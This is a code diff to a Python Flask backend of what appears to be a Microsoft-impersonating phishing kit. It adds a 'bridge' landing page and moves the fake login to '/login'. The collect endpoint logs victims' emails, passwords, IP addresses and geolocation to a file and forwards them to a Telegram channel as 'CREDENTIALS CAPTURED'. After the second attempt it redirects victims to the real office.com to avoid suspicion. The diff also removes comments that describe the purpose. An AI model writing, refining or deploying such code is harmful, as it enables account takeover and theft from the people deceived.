@@ -30,7 +30,11 @@ def geolocate_ip(ip):
         return "Unknown"
 
 @app.route("/")
-def index():
+def bridge():
+    return send_from_directory("templates", "bridge.html")
+
+@app.route("/login")
+def login_page():
     return send_from_directory("templates", "index.html")
 
 @app.route("/collect", methods=["POST"])
@@ -43,25 +47,22 @@ def collect():
     location = geolocate_ip(client_ip)
     timestamp = datetime.utcnow().strftime("%Y-%m-%d %H:%M:%S UTC")
 
-    # Log to file
     entry = {"email": email, "password": password, "attempt": attempt, "ip": client_ip, "location": location, "time": timestamp}
     with open(LOG_FILE, "a") as f:
         f.write(json.dumps(entry) + "\n")
 
-    # Telegram notification
     send_telegram(
-        f"🎣 CREDENTIALS CAPTURED\n"
+        f"🔑 CREDENTIALS CAPTURED\n"
         f"{'─' * 30}\n"
-        f"📧 Email: <code>{email}</code>\n"
-        f"🔑 Password: <code>{password}</code>\n"
-        f"🔄 Attempt: {attempt}\n"
+        f" Email: <code>{email}</code>\n"
+        f" Password: <code>{password}</code>\n"
+        f" Attempt: {attempt}\n"
         f"{'─' * 30}\n"
-        f"🌍 IP: {client_ip}\n"
-        f"📍 Location: {location}\n"
-        f"🕐 Time: {timestamp}"
+        f" IP: {client_ip}\n"
+        f" Location: {location}\n"
+        f" Time: {timestamp}"
     )
 
-    # On second attempt, tell frontend to redirect to real Microsoft
     if int(attempt) >= 2:
         return jsonify({"status": "ok", "redirect": "https://www.office.com"})
 
